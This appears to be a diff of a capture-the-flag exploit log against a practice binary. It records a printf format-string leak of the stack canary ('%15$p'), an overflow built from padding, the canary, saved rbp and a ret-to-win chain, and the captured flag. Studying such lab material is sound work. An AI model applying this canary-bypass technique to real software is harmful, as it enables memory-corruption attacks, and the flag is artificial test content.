@@ -3,7 +3,7 @@
     buffer at rbp-: 0x50
     canary at rbp-: 0x8
 [*] Find the printf argument index of the canary: leak %N$p and look for a word ending in 00
-    canary (%15$p): 0x3fcf9c84902ac400
+    canary (%15$p): 0xbd5382f1715bf00
 [*] Overflow: padding to the canary, the canary itself, saved rbp, then ret + win
     program output: b'Canary preserved.\nFLAG{leak_the_canary_keep_it_alive}\n\n'
 [+] FLAG: FLAG{leak_the_canary_keep_it_alive}
